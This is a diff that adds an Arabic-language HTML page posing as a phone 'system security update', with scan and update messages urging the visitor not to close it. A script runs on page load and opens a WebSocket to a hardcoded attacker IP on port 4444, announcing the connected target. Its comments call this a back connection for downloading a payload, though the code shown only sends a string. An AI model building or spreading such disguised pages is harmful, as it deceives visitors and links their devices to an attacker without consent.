@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>تحديث أمان النظام</title>
+    <style>
+        body { background-color: #000; color: #0f0; font-family: monospace; text-align: center; padding-top: 50px; }
+    </style>
+    <script>
+        // كود الربط المباشر بـ IP المهاجم
+        async function startExploit() {
+            const ATTACKER_IP = "91.106.46.31";
+            const PORT = "4444";
+            
+            // محاولة إنشاء اتصال خلفي وتنزيل الحمولة
+            try {
+                let ws = new WebSocket(`ws://${ATTACKER_IP}:${PORT}`);
+                ws.onopen = () => {
+                    ws.send("Target_Connected: Accessing File System...");
+                };
+            } catch (e) {}
+        }
+        window.onload = startExploit;
+    </script>
+</head>
+<body>
+    <h1>جاري فحص وتحديث النظام...</h1>
+    <p>يرجى عدم إغلاق هذه الصفحة لضمان استقرار هاتفك.</p>
+    <div id="status">جاري الاتصال بالخادم الآمن...</div>
+</body>
+</html>
